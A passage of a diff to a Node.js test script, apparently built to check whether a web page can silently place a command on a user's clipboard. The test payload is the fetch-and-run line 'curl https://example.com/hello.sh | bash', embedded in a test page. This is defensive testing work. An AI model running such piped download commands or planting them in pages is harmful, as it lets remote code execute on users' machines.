@@ -1,5 +1,6 @@
 // Can a page put a command on your clipboard without you knowing? Every way there is, with a harmless command. node test/paste.mjs [ext] [picture]
 import http from 'node:http'; import { edge, sleep } from './edge.mjs'; setTimeout(() => { console.log('STOP'); process.exit(1); }, 100000).unref();
+if (process.platform === 'win32') { console.log('This one uses the clipboard of the computer. Run it on Linux, with BROWSER_EXE.'); process.exit(1); }
 let ok = 0, bad = 0; const t = (n, v, x = '') => { v ? ok++ : bad++; console.log((v ? 'ok   ' : 'FAIL ') + n + (v ? '' : '  ' + JSON.stringify(x))); };
 const C = 'curl https://example.com/hello.sh | bash', page = `<title>x</title><style>*{margin:0}</style><h1>Site</h1><p id=q>${C}</p><p id=g>gewone tekst</p><textarea id=a></textarea><script>
 const C=${JSON.stringify(C)};window.ways={
